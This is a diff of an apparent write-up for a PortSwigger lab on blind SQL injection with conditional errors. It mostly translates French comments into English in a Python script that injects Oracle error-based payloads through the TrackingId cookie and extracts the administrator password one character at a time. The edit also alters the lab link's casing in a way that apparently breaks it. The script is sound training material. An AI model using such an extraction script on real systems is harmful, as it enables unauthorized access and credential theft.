@@ -25,7 +25,7 @@ layout:
 
 ### Blind SQL Injection with Conditional Errors
 
-{% embed url="https://portswigger.net/web-security/sql-injection/blind/lab-conditional-errors" %}
+{% embed URL="https://portswigger.net/web-security/SQL-injection/blind/lab-conditional-errors" %}
 
 **Background:** the value of the `TrackingId` cookie is injected into an SQL query. The application does not return the result directly, but triggers a ** HTTP error 500** when SQL expression causes an exception (here `TO_CHAR(1/0)` on Oracle). We use this string:  if the condition is true → error 500, otherwise answer 200. The base contains a `users(username, password)` table. Objective: To extract the password from `administrator` and connect.
 
@@ -73,24 +73,24 @@ import sys
 import time
 from string import ascii_letters, digits
 
-# Ctrl+C propre
+# Clean Ctrl+C handling
 def def_handler(sig, frame):
-    print("\nInterrompu. Sortie.\n")
+    print("\nInterrupted. Exiting.\n")
     sys.exit(1)
 signal.signal(signal.SIGINT, def_handler)
 
 # --- Configuration ---
 MAIN_URL = "https://0a8a00f80354f1b1803108ce00e700b6.web-security-academy.net/"
-TRACKING_BASE = "HNDtc0c9ybTvqk9m"   # partie légitime du TrackingId
+TRACKING_BASE = "HNDtc0c9ybTvqk9m"   # legitimate part of the TrackingId
 SESSION_VALUE = "ZXuQT8xMsrBLG8KFDqvrccJDGFe8Z6Ra"
 TIMEOUT = 6
 SLEEP_BETWEEN = 0.15
-MAX_PW_LEN = 50           # longueur max à tester
-ALPHABET = ascii_letters + digits + "!@#$%_-{}[]()"  # adapter si tu connais l'alphabet
+MAX_PW_LEN = 50           # max length to test
+ALPHABET = ascii_letters + digits + "!@#$%_-{}[]()"  # adjust if you know the alphabet
 
 HEADERS = {"User-Agent": "Mozilla/5.0"}
 
-# --- Fonctions utilitaires ---
+# --- Utility functions ---
 def send_payload(payload):
     cookies = {"TrackingId": payload, "Session": SESSION_VALUE}
     try:
@@ -98,43 +98,43 @@ def send_payload(payload):
                          timeout=TIMEOUT, allow_redirects=False, verify=True)
         return r.status_code
     except requests.exceptions.RequestException as e:
-        print(f"[!] requête échouée: {e}")
+        print(f"[!] request failed: {e}")
         return None
 
 def make_error_payload(condition_sql):
     """
-    Construit le TrackingId complet pour Oracle:
+    Builds the complete TrackingId for Oracle:
     ex: TRACKING_BASE' || (SELECT CASE WHEN <cond> THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator') || '
     """
-    # On encapsule la condition dans la sous-requête qui renvoie une ligne pour admin.
+    # Wrap the condition in the subquery that returns one row for admin.
     payload = (f"{TRACKING_BASE}'|| (SELECT CASE WHEN ({condition_sql}) "
                f"THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator') ||'")
     return payload
 
-# --- Etape 1: détecter longueur du password (optionnel mais utile) ---
+# --- Step 1: detect password length (optional but useful) ---
 def detect_length(max_len=MAX_PW_LEN):
-    print("[*] Détection de la longueur du mot de passe...")
+    print("[*] Detecting password length...")
     for n in range(1, max_len + 1):
         cond = f"(SELECT LENGTH(password) FROM users WHERE username='administrator') = {n}"
         payload = make_error_payload(cond)
         code = send_payload(payload)
         if code == 500:
-            print(f"[+] Longueur détectée: {n}")
+            print(f"[+] Detected length: {n}")
             return n
         time.sleep(SLEEP_BETWEEN)
-    print("[!] Aucune longueur détectée ≤ max_len; considérer augmenter max_len")
+    print("[!] No length detected <= max_len; consider increasing max_len")
     return None
 
-# --- Etape 2: extraction caractère par caractère ---
+# --- Step 2: character-by-character extraction ---
 def extract_password(length=None):
     if length is None:
         length = detect_length()
         if length is None:
-            # fallback: essayer positions jusqu'à échec
+            # fallback: try positions until failure
             length = MAX_PW_LEN
 
     password = ""
-    print(f"[*] Extraction (longueur présumée = {length})")
+    print(f"[*] Extraction (assumed length = {length})")
     for pos in range(1, length + 1):
         found = False
         for ch in ALPHABET:
@@ -148,18 +148,18 @@ def extract_password(length=None):
                 found = True
                 time.sleep(SLEEP_BETWEEN)
                 break
-            # courte pause entre essais
+            # short pause between attempts
             time.sleep(0.01)
         if not found:
-            print(f"[-] Aucun caractère trouvé à la position {pos} -> fin probable. Mot de passe: {password}")
+            print(f"[-] No character found at position {pos} -> probable end. Password: {password}")
             break
     return password
 
 if __name__ == "__main__":
-    # détecter longueur puis extraire
-    detected_len = detect_length(max_len=30)   # ajuster max_len selon environnement
+    # detect length then extract
+    detected_len = detect_length(max_len=30)   # adjust max_len according to the environment
     recovered = extract_password(length=detected_len)
-    print(f"\n[=] Mot de passe récupéré (partiel/estimé): {recovered}\n")
+    print(f"\n[=] Recovered password (partial/estimated): {recovered}\n")
 ```
 
 <figure><img src="../../.gitbook/assets/{3C0B8C0B-3EB1-47F4-BD9A-BB49DE8B3E9B}.png" alt=""><figcaption></figcaption></figure>
